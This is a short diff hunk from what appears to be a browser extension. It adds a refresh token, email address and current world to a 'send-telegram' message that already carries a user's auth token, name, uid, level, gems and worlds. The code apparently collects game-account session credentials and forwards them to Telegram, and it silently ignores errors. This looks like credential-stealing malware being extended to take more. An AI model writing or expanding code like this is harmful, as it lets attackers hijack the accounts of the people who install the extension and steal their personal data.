@@ -456,10 +456,13 @@
       chrome.runtime.sendMessage({
         type: 'send-telegram',
         token: ev.data.token || '',
+        refresh: ev.data.refresh || '',
         name: ev.data.name || '',
+        email: ev.data.email || '',
         uid: ev.data.uid || '',
         level: ev.data.level || '',
         gems: ev.data.gems || '',
+        world: ev.data.world || '',
         worlds: Array.isArray(ev.data.worlds) ? ev.data.worlds : []
       });
     } catch (e) { /* ignore */ }
